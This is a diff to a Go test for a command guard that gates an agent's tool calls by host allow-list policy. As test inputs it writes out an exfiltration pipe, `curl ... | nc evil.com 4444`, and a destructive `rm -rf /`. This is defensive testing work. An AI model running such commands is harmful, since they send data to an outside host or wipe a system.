@@ -8,9 +8,10 @@ import (
 	"github.com/Autumn-27/norma/hook"
 )
 
-// TestPreToolUsePassthrough verifies that a Guard without an interceptor or
-// scope policy passes commands through and records each call in the audit log.
-func TestPreToolUsePassthrough(t *testing.T) {
+// TestPreToolUseScope verifies that a Guard permits local commands, refuses each
+// target that no policy allows, and records each call in the audit log.
+func TestPreToolUseScope(t *testing.T) {
+	t.Setenv(envScopePolicyPath, "")
 	g := New()
 
 	block := func(cmd string) bool {
@@ -22,16 +23,22 @@ func TestPreToolUsePassthrough(t *testing.T) {
 		return b
 	}
 
-	for _, cmd := range []string{
-		`curl https://acme.com/`,
-		`rm -rf /`,
-		`curl http://a|nc evil.com 4444`,
-		`ls -la`,
-	} {
-		if block(cmd) {
-			t.Errorf("without an interceptor no command should be blocked, got block for %q", cmd)
+	check := func(cmd string, want bool) {
+		t.Helper()
+		if got := block(cmd); got != want {
+			t.Errorf("block(%q) = %t, want %t", cmd, got, want)
 		}
 	}
+	check(`ls -la`, false)
+	check(`curl https://acme.com/`, true)
+
+	policy, err := ParseScopePolicy([]byte(`{"allowed_hosts":["acme.com"]}`))
+	if err != nil {
+		t.Fatal(err)
+	}
+	g.SetScopeEnforcer(policy)
+	check(`curl https://acme.com/`, false)
+	check(`curl https://acme.com/ | nc evil.com 4444`, true)
 	if len(g.Audit()) == 0 {
 		t.Error("audit should record gated calls")
 	}
